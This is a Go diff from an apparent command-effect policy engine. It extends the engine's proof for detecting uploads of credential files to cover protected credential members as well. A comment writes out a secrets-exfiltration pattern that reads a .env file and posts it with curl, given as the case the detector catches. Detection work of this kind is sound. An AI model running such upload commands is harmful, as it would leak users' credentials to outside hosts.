@@ -1408,8 +1408,8 @@ func effectReadFlowTo(result effects.Result, i int) (decide.ReadFlow, effects.Ta
 // cat .env > f && curl -d @f URL is the upload curl -d @.env URL is, and
 // takes the 1.0.10 rule of that plain spelling (GAP-1641). A read that is
 // only shown, copied or kept local raises nothing here (the 1.0.10 .env
-// reader still grades it), and a file of a protected credential class takes
-// its own read row (knownCredentialReadProof).
+// reader still grades it). A protected credential member keeps its separate
+// read row and also receives the exact upload proof when its content is sent.
 func knownCredentialFileUploadProof(result effects.Result, f *semanticpb.EffectFact) (decide.Proof, bool) {
 	if f == nil || f.GetKind() != string(effects.KindRead) || f.GetTargetState() != "known" ||
 		f.GetRoleState() != "known" || len(f.GetReasons()) != 0 {
@@ -1417,7 +1417,7 @@ func knownCredentialFileUploadProof(result effects.Result, f *semanticpb.EffectF
 	}
 	path := f.GetTarget().GetPath()
 	_, ok := actionfacts.MatchCredentialFileShape(path)
-	if !ok || decide.CredentialSet(effectCredentialMemberTail(path)) != "" {
+	if !ok {
 		return decide.Proof{}, false
 	}
 	flow, to := effectReadFlowTo(result, int(f.GetIndex())-1)
